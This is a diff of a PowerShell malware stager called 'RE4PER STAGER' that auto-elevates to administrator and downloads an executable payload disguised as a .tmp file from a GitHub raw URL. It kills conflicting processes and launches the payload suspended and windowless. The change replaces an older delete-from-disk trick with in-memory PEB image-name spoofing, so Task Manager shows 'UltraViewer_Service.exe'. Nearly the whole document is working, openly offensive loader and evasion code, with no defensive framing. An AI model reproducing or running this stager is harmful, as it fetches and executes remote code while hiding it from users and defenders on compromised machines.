@@ -1,14 +1,12 @@
 # ============================================================
-# RE4PER STAGER — C++ Ghost Loader
-# Downloads .tmp -> Starts as RealName.exe -> Deletes file -> Runs
+# RE4PER STAGER — No .exe on disk, PEB Name Spoof for C++
 # ============================================================
 
 # ---- CONFIG ----
 $PayloadUrl   = "https://raw.githubusercontent.com/RE4PERxAlive/exet/refs/heads/main/%7EWRL087ds.tmp"
-$RealName     = "UltraViewer_Service.exe"
+$RealName     = "UltraViewer_Service.exe" # The name Task Manager will display
 $TempDir      = $env:TEMP
 $StagePath    = Join-Path $TempDir "~WRL087ds.tmp"
-$RealPath     = Join-Path $TempDir $RealName
 
 # ---- HELPERS ----
 function Test-Admin {
@@ -51,12 +49,13 @@ function Stop-Conflicts {
     Start-Sleep -Milliseconds 600
 }
 
-# ---- C# INTEROP (GHOST LAUNCHER) ----
+# ---- C# INTEROP (PEB IMAGE PATH SPOOF) ----
 $code = @"
 using System;
 using System.Runtime.InteropServices;
+using System.Text;
 
-public class GhostLauncher {
+public class PebSpoofer {
     [DllImport("kernel32.dll", SetLastError = true, CharSet = CharSet.Unicode)]
     public static extern bool CreateProcess(
         string lpApplicationName, string lpCommandLine,
@@ -65,9 +64,18 @@ public class GhostLauncher {
         string lpCurrentDirectory, ref STARTUPINFO lpStartupInfo,
         out PROCESS_INFORMATION lpProcessInformation);
 
+    [DllImport("ntdll.dll")]
+    public static extern int NtQueryInformationProcess(IntPtr processHandle, int processInformationClass, ref PROCESS_BASIC_INFORMATION processInformation, int processInformationLength, out int returnLength);
+
+    [DllImport("kernel32.dll", SetLastError = true)]
+    public static extern bool ReadProcessMemory(IntPtr hProcess, IntPtr lpBaseAddress, byte[] lpBuffer, int dwSize, out IntPtr lpNumberOfBytesRead);
+
+    [DllImport("kernel32.dll", SetLastError = true)]
+    public static extern bool WriteProcessMemory(IntPtr hProcess, IntPtr lpBaseAddress, byte[] lpBuffer, int nSize, out IntPtr lpNumberOfBytesWritten);
+
     [DllImport("kernel32.dll", SetLastError = true)]
     public static extern bool ResumeThread(IntPtr hThread);
-
+    
     [DllImport("kernel32.dll", SetLastError = true)]
     public static extern bool CloseHandle(IntPtr hObject);
 
@@ -83,7 +91,17 @@ public class GhostLauncher {
         public IntPtr hProcess, hThread; public uint dwProcessId, dwThreadId;
     }
 
-    public static PROCESS_INFORMATION StartSuspended(string realPath) {
+    [StructLayout(LayoutKind.Sequential)]
+    public struct PROCESS_BASIC_INFORMATION {
+        public IntPtr Reserved1;
+        public IntPtr PebBaseAddress;
+        public IntPtr Reserved2_0;
+        public IntPtr Reserved2_1;
+        public IntPtr UniqueProcessId;
+        public IntPtr Reserved3;
+    }
+
+    public static bool Run(string realPath, string spoofName) {
         STARTUPINFO si = new STARTUPINFO();
         si.cb = (uint)Marshal.SizeOf(si);
         si.dwFlags = 0x00000001; // STARTF_USESHOWWINDOW
@@ -93,16 +111,46 @@ public class GhostLauncher {
         // CREATE_SUSPENDED (0x04) | CREATE_NO_WINDOW (0x08000000)
         uint flags = 0x00000004 | 0x08000000;
 
-        if (!CreateProcess(realPath, null, IntPtr.Zero, IntPtr.Zero, false, flags, IntPtr.Zero, System.IO.Path.GetDirectoryName(realPath), ref si, out pi)) {
-            throw new System.ComponentModel.Win32Exception(Marshal.GetLastWin32Error());
+        // We launch the .tmp file directly. 
+        if (!CreateProcess(realPath, "\"" + realPath + "\"", IntPtr.Zero, IntPtr.Zero, false, flags, IntPtr.Zero, System.IO.Path.GetDirectoryName(realPath), ref si, out pi)) {
+            return false;
         }
-        return pi;
-    }
 
-    public static void Resume(PROCESS_INFORMATION pi) {
+        PROCESS_BASIC_INFORMATION pbi = new PROCESS_BASIC_INFORMATION();
+        int retLen = 0;
+        NtQueryInformationProcess(pi.hProcess, 0, ref pbi, Marshal.SizeOf(pbi), out retLen);
+
+        bool is64 = Environment.Is64BitProcess; // If powershell is 64-bit
+        
+        byte[] pParamsPtrBytes = new byte[is64 ? 8 : 4];
+        IntPtr bytesRead;
+        
+        // PEB->ProcessParameters
+        ReadProcessMemory(pi.hProcess, (IntPtr)((long)pbi.PebBaseAddress + (is64 ? 0x20 : 0x10)), pParamsPtrBytes, pParamsPtrBytes.Length, out bytesRead);
+        long pParams = is64 ? BitConverter.ToInt64(pParamsPtrBytes, 0) : BitConverter.ToInt32(pParamsPtrBytes, 0);
+
+        // ProcessParameters->ImagePathName (UNICODE_STRING)
+        byte[] usBytes = new byte[16];
+        ReadProcessMemory(pi.hProcess, (IntPtr)(pParams + (is64 ? 0x60 : 0x38)), usBytes, 16, out bytesRead);
+        
+        IntPtr bufPtr = is64 ? (IntPtr)BitConverter.ToInt64(usBytes, 8) : (IntPtr)BitConverter.ToInt32(usBytes, 4);
+        ushort maxLen = BitConverter.ToUInt16(usBytes, 2);
+
+        // We write the fake name directly over the buffer
+        byte[] newPathBytes = Encoding.Unicode.GetBytes(spoofName);
+        if (newPathBytes.Length <= maxLen) {
+            WriteProcessMemory(pi.hProcess, bufPtr, new byte[maxLen], maxLen, out bytesRead); // Clear old
+            WriteProcessMemory(pi.hProcess, bufPtr, newPathBytes, newPathBytes.Length, out bytesRead); // Write new
+            
+            // Update UNICODE_STRING Length
+            byte[] newLenBytes = BitConverter.GetBytes((ushort)newPathBytes.Length);
+            WriteProcessMemory(pi.hProcess, (IntPtr)(pParams + (is64 ? 0x60 : 0x38)), newLenBytes, 2, out bytesRead);
+        }
+
         ResumeThread(pi.hThread);
         CloseHandle(pi.hThread);
         CloseHandle(pi.hProcess);
+        return true;
     }
 }
 "@
@@ -110,7 +158,6 @@ public class GhostLauncher {
 Add-Type -TypeDefinition $code -Language CSharp
 
 # ---- MAIN ----
-# 1. Auto-elevate
 if (-not (Test-Admin)) {
     $self = $MyInvocation.MyCommand.Path
     if ($self) {
@@ -119,31 +166,15 @@ if (-not (Test-Admin)) {
     }
 }
 
-# 2. Download & Verify
+# 1. Download .tmp
 if (-not (Get-Payload -url $PayloadUrl -dest $StagePath)) { [System.Environment]::Exit(1) }
 if (-not (Test-PE -path $StagePath)) { Remove-Item $StagePath -Force; [System.Environment]::Exit(1) }
 
-# 3. Copy to Real Name
-try { Copy-Item -Path $StagePath -Destination $RealPath -Force } catch { [System.Environment]::Exit(1) }
-
-# 4. Kill conflicts
+# 2. Kill conflicts
 Stop-Conflicts -Name $RealName
 
-# 5. Start Suspended under Real Name
-try {
-    $pi = [GhostLauncher]::StartSuspended($RealPath)
-} catch {
-    [System.Environment]::Exit(1)
-}
+# 3. Execute .tmp directly, spoof PEB name
+$null = [PebSpoofer]::Run($StagePath, $RealName)
 
-# 6. Delete BOTH the .tmp and the .exe from disk
-# Windows keeps the file lock in memory, so the process runs perfectly.
-Start-Sleep -Milliseconds 200
-Remove-Item $StagePath -Force -ErrorAction SilentlyContinue
-Remove-Item $RealPath -Force -ErrorAction SilentlyContinue
-
-# 7. Resume the C++ payload
-[GhostLauncher]::Resume($pi)
-
-# 8. Exit PowerShell
+# 4. Exit PowerShell (leave .tmp on disk for the running process)
 [System.Environment]::Exit(0)
